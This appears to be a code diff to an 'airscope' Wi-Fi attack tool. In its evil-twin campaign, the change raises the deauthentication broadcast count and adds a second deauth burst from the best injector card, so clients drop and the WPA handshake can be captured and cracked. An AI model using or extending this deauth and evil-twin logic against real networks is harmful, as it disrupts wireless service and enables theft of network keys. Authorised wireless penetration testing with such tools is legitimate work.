@@ -26,6 +26,7 @@ from airscope.persist.vault import Vault
 _POLL_SEC = 0.25
 _REFERENCE_TIMEOUT_SEC = 120.0
 _DEAUTH_PERIOD_SEC = 0.5
+_DEAUTH_BCAST_COUNT = 20
 _ONLINE_LIMIT = 100_000
 _YIELD_EVERY = 2_000
 _PROGRESS_EVERY_SEC = 10.0
@@ -319,7 +320,7 @@ class EvilTwinCampaign(Campaign):
                 return False
             if self._crackable_instances(self.ap.bssid.lower()):
                 return True
-            await self._deauth_once()
+            await self._deauth_once(use_channel_card=True)
             deauths_sent += 1
             now = time.monotonic()
             if now - last_progress >= _PROGRESS_EVERY_SEC:
@@ -383,10 +384,19 @@ class EvilTwinCampaign(Campaign):
 
         return asyncio.create_task(_loop())
 
-    async def _deauth_once(self) -> None:
+    async def _deauth_once(self, *, use_channel_card: bool = False) -> None:
         for client in self._target_clients():
             await self.punt_iface.deauth_client(self.ap.bssid, client.mac, rounds=2)
-        await self.punt_iface.deauth_broadcast(self.ap.bssid, count=8)
+        await self.punt_iface.deauth_broadcast(self.ap.bssid, count=_DEAUTH_BCAST_COUNT)
+        # The user-picked punt card can be a weak injector (observed on an AWUS1900: 120 s of
+        # deauth forced no reconnect, while the channel-parked card did it at once). In Step 1
+        # also broadcast from the array's best injector for this channel -- the same card the
+        # manual "Deauth all" uses -- so capturing the reference handshake never depends on which
+        # adapter the user picked as the deauth card.
+        if use_channel_card:
+            ch_card = self.array.select_iface(self.ap.channel)
+            if ch_card is not None and ch_card is not self.punt_iface:
+                await ch_card.deauth_broadcast(self.ap.bssid, count=_DEAUTH_BCAST_COUNT)
 
     # ----- Step 3: online MIC recovery over the twin's 4-way --------------------
 
